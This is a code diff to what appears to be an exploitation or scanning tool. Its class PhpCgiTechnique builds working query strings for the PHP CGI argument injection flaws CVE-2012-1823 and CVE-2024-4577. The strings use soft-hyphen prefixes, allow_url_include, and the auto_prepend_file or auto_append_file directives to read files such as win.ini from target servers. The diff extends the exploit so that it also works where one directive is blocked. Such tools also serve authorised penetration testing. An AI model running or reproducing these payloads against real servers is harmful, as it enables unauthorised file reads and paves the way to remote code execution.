@@ -47,7 +47,8 @@ class PhpCgiTechnique(BaseTechnique):
         '%ADi', '%ADl', '%ADm', '%ADq', '%ADv', '%ADw',
     ]
 
-    # Files to try for detection (file read via auto_prepend_file)
+    INCLUDE_DIRECTIVES = ['auto_prepend_file', 'auto_append_file']
+
     DETECT_FILES_WINDOWS = [
         ('C:/windows/win.ini', ['[fonts]', 'for 16-bit app support']),
     ]
@@ -87,18 +88,13 @@ class PhpCgiTechnique(BaseTechnique):
     # ------------------------------------------------------------------
 
     def _build_cgi_query(self, value, first_d='-d',
-                         need_url_include=False):
-        """Build the CGI exploit query string.
-
-        Only the first ``-d`` uses the soft hyphen prefix for
-        CVE-2024-4577; all subsequent ``-d`` are normal.
-        All ``=`` are encoded as ``%3d``.
-        """
+                         need_url_include=False,
+                         include_directive='auto_prepend_file'):
         q = (f'{first_d}+cgi.force_redirect%3d0'
              f'+-d+cgi.redirect_status_env')
         if need_url_include:
             q += '+-d+allow_url_include%3d1'
-        q += f'+-d+auto_prepend_file%3d{value}'
+        q += f'+-d+{include_directive}%3d{value}'
         return q
 
     def _get_detect_files(self):
@@ -146,34 +142,41 @@ class PhpCgiTechnique(BaseTechnique):
             "PHP CGI detected (source display via ?-s)", bold=True)
 
         # Verify with file read
-        for file_path, markers in self._get_detect_files():
-            query = self._build_cgi_query(file_path)
-            exploit_url = f'{base_url}?{query}'
-            self.logger.payload(exploit_url)
+        for directive in self.INCLUDE_DIRECTIVES:
+            for file_path, markers in self._get_detect_files():
+                query = self._build_cgi_query(
+                    file_path, include_directive=directive)
+                exploit_url = f'{base_url}?{query}'
+                self.logger.payload(exploit_url)
 
-            resp2 = self.client.send_request(url_override=exploit_url)
-            if resp2 == 'Q':
-                return 'Q'
+                resp2 = self.client.send_request(
+                    url_override=exploit_url)
+                if resp2 == 'Q':
+                    return 'Q'
 
-            if resp2 and resp2 != '':
-                if any(m in resp2.body for m in markers):
-                    self.logger.info(
-                        f"target is vulnerable to CVE-2012-1823 — "
-                        f"file read confirmed via PHP CGI "
-                        f"argument injection "
-                        f"(read {file_path})!",
-                        bold=True)
-                    return Finding(
-                        http_method='GET',
-                        param_name=param_name,
-                        technique_type='CVE-2012-1823 (PHP CGI)',
-                        payload=query,
-                        move=0,
-                    )
+                if resp2 and resp2 != '':
+                    if any(m in resp2.body for m in markers):
+                        self.logger.info(
+                            f"target is vulnerable to CVE-2012-1823"
+                            f" — file read confirmed via PHP CGI "
+                            f"argument injection "
+                            f"({directive}, read {file_path})!",
+                            bold=True)
+                        return Finding(
+                            http_method='GET',
+                            param_name=param_name,
+                            technique_type='CVE-2012-1823 (PHP CGI)',
+                            payload=query,
+                            move=0,
+                            extra={
+                                'include_directive': directive,
+                            },
+                        )
 
         self.logger.info(
             "PHP CGI detected but file read failed "
-            "(auto_prepend_file may be restricted)")
+            "(auto_prepend_file/auto_append_file "
+            "may be restricted)")
         return None
 
     # ------------------------------------------------------------------
@@ -211,43 +214,50 @@ class PhpCgiTechnique(BaseTechnique):
             self.logger.info("php-cgi.exe not found")
             return None
 
-        # Verify with file read — try each soft hyphen prefix
-        for prefix in self.SOFT_HYPHEN_PREFIXES:
-            for file_path, markers in self._get_detect_files():
-                query = self._build_cgi_query(
-                    file_path, first_d=prefix)
-                exploit_url = f'{origin}{cgi_path}?{query}'
+        # Verify with file read — try each include directive
+        # and soft hyphen prefix
+        for directive in self.INCLUDE_DIRECTIVES:
+            for prefix in self.SOFT_HYPHEN_PREFIXES:
+                for file_path, markers in self._get_detect_files():
+                    query = self._build_cgi_query(
+                        file_path, first_d=prefix,
+                        include_directive=directive)
+                    exploit_url = f'{origin}{cgi_path}?{query}'
 
-                self.logger.info(
-                    f"attempting CVE-2024-4577 file read "
-                    f"({file_path}, prefix {prefix})")
-                self.logger.payload(exploit_url)
+                    self.logger.info(
+                        f"attempting CVE-2024-4577 file read "
+                        f"({file_path}, prefix {prefix}, "
+                        f"{directive})")
+                    self.logger.payload(exploit_url)
 
-                resp2 = self.client.send_request(
-                    url_override=exploit_url)
-                if resp2 == 'Q':
-                    return 'Q'
+                    resp2 = self.client.send_request(
+                        url_override=exploit_url)
+                    if resp2 == 'Q':
+                        return 'Q'
 
-                if resp2 and resp2 != '':
-                    if any(m in resp2.body for m in markers):
-                        self.logger.info(
-                            f"target is vulnerable to CVE-2024-4577"
-                            f" — file read confirmed via PHP CGI "
-                            f"argument injection bypass "
-                            f"(prefix {prefix}) "
-                            f"(read {file_path})!",
-                            bold=True)
-                        return Finding(
-                            http_method='GET',
-                            param_name=param_name,
-                            technique_type='CVE-2024-4577 (PHP CGI)',
-                            payload=query,
-                            move=0,
-                            extra={
-                                'cgi_path': cgi_path,
-                                'soft_hyphen_prefix': prefix,
-                            },
-                    )
+                    if resp2 and resp2 != '':
+                        if any(m in resp2.body for m in markers):
+                            self.logger.info(
+                                f"target is vulnerable to "
+                                f"CVE-2024-4577 — file read "
+                                f"confirmed via PHP CGI argument "
+                                f"injection bypass "
+                                f"(prefix {prefix}, {directive}) "
+                                f"(read {file_path})!",
+                                bold=True)
+                            return Finding(
+                                http_method='GET',
+                                param_name=param_name,
+                                technique_type=(
+                                    'CVE-2024-4577 (PHP CGI)'),
+                                payload=query,
+                                move=0,
+                                extra={
+                                    'cgi_path': cgi_path,
+                                    'soft_hyphen_prefix': prefix,
+                                    'include_directive': directive,
+                                },
+                            )
 
         self.logger.info(
             "php-cgi.exe found but CVE-2024-4577 file read failed")
